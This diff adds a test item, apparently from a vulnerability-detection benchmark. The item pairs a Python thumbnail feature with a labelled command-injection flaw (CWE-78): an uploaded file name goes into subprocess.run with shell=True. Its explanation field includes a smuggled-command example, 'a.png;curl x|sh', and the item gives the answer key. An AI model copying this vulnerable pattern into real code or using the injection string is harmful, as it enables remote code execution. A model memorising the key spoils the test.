@@ -1,0 +1,45 @@
+id = "py-cmdi-thumbnail"
+language = "python"
+pr_title = "Generate thumbnails for uploaded images"
+pr_body = "Calls ImageMagick after upload so the gallery can show 200px thumbnails."
+vulnerable = true
+cwe = "CWE-78"
+severity = "critical"
+file = "gallery/thumbs.py"
+anchor = "subprocess.run(cmd, shell=True"
+span = 0
+keywords = ["command", "injection", "shell", "subprocess"]
+explanation = "The uploaded file name goes into a shell command line, so a name like a.png;curl x|sh runs commands. Pass an argument list without shell=True."
+before = '''
+import os
+
+UPLOAD_DIR = "/srv/gallery/uploads"
+THUMB_DIR = "/srv/gallery/thumbs"
+
+
+def save_upload(name: str, data: bytes) -> str:
+    path = os.path.join(UPLOAD_DIR, os.path.basename(name))
+    with open(path, "wb") as fh:
+        fh.write(data)
+    return path
+'''
+after = '''
+import os
+import subprocess
+
+UPLOAD_DIR = "/srv/gallery/uploads"
+THUMB_DIR = "/srv/gallery/thumbs"
+
+
+def save_upload(name: str, data: bytes) -> str:
+    path = os.path.join(UPLOAD_DIR, os.path.basename(name))
+    with open(path, "wb") as fh:
+        fh.write(data)
+    make_thumbnail(name)
+    return path
+
+
+def make_thumbnail(name: str) -> None:
+    cmd = f"convert {UPLOAD_DIR}/{name} -thumbnail 200x200 {THUMB_DIR}/{name}"
+    subprocess.run(cmd, shell=True, check=True, timeout=30)
+'''
